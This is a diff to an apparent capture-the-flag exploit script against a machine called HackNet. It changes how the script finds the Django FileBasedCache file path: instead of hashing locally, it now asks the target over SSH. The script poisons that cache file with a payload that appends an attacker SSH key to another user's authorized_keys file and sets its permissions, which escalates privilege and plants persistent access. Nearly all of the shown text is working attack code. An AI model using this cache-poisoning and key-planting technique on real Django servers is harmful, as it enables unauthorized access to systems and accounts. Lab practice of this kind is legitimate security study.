@@ -203,14 +203,27 @@ def recover_web_record(
     return require_flag(flags[0], "Web"), password_match.group(1)
 
 
-def cache_header_filename(http_host: str) -> str:
-    # Django 4.2.16 _generate_cache_header_key() plus _i18n_cache_key_suffix().
-    # HackNet uses an empty cache key prefix, en-us and UTC.
-    absolute_uri = f"http://{http_host}/explore"
-    url_digest = hashlib.md5(absolute_uri.encode("ascii")).hexdigest()
-    cache_key = f"views.decorators.cache.cache_header..{url_digest}.en-us.UTC"
-    return hashlib.md5(cache_key.encode("ascii")).hexdigest() + ".djcache"
-
+def cache_header_path(mikey: paramiko.SSHClient, http_host: str) -> str:
+    # Ask the target's installed Django backend for its exact FileBasedCache path.
+    code = (
+        "import django; django.setup(); "
+        "from django.conf import settings; "
+        "from django.test import RequestFactory; "
+        "from django.utils.cache import _generate_cache_header_key; "
+        "from django.core.cache import caches; "
+        f"request=RequestFactory().get('/explore', HTTP_HOST={http_host!r}); "
+        "key=_generate_cache_header_key(settings.CACHE_MIDDLEWARE_KEY_PREFIX, request); "
+        "print(caches['default']._key_to_file(key))"
+    )
+    command = (
+        "cd /var/www/HackNet && "
+        "DJANGO_SETTINGS_MODULE=HackNet.settings /opt/venv/bin/python -c "
+        + shlex.quote(code)
+    )
+    path = ssh_output(mikey, command)
+    if not path.startswith("/var/tmp/django_cache/") or not path.endswith(".djcache"):
+        raise RuntimeError(f"Django returned an unexpected cache path: {path}")
+    return path
 
 class CachePayload:
     """Execute the authorized SSH-key installation, then return a cache miss."""
@@ -245,8 +258,7 @@ def install_sandy_key_via_cache(
         + " >> /home/sandy/.ssh/authorized_keys && chmod 0600 /home/sandy/.ssh/authorized_keys"
     )
 
-    filename = cache_header_filename(http_host)
-    remote_path = f"/var/tmp/django_cache/{filename}"
+    remote_path = cache_header_path(mikey, http_host)
     backup_path = remote_path + ".ttp-backup"
     expiry = time.time() + 120
     cache_blob = (
